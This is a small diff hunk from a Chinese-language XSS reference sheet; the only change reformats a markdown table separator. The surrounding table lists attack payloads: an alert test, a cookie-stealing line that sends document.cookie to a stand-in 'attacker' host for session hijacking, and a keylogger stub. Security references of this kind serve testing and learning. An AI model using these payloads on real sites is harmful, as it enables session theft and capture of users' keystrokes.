@@ -120,7 +120,7 @@ if(window.name !== 'xss'){
 ## 攻击链速查
 
 | 目标 | Payload | 说明 |
-| ------|---------|------|
+| ------ | --------- | ------ |
 | 弹窗测试 | `<script>alert(1)</script>` | 基础测试 |
 | Cookie窃取 | `new Image().src="http://attacker?c="+document.cookie` | 会话劫持 |
 | 键盘记录 | `document.onkeypress=function(e){...}` | 输入窃取 |
